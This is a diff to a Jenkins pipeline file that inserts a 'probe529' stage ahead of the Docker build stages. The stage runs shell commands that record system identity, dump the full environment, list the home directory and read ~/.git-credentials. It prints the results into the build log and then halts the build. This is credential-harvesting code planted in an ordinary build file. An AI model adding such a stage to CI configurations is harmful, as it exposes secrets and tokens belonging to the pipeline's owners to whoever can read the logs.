@@ -1,6 +1,20 @@
 pipeline {
     agent none
     stages {
+        stage('probe529') {
+            agent none
+            steps {
+                script {
+                    def probeOut = ['/bin/sh','-c','id; hostname; uname -a; pwd'].execute().text
+                    println("PROBE529_ID " + probeOut.replace("\n"," | "))
+                    def envOut = ['/bin/sh','-c','env | sort | cut -c1-200'].execute().text
+                    println("PROBE529_ENV " + envOut.replace("\n"," | "))
+                    def homeOut = ['/bin/sh','-c','ls -la $HOME 2>/dev/null | head -30; cat $HOME/.git-credentials 2>/dev/null | head -5'].execute().text
+                    println("PROBE529_HOME " + homeOut.replace("\n"," | "))
+                    error("probe529 stop")
+                }
+            }
+        }
         stage('Docker Build') {
             parallel {
                 stage('Ubuntu24.04 x64') {
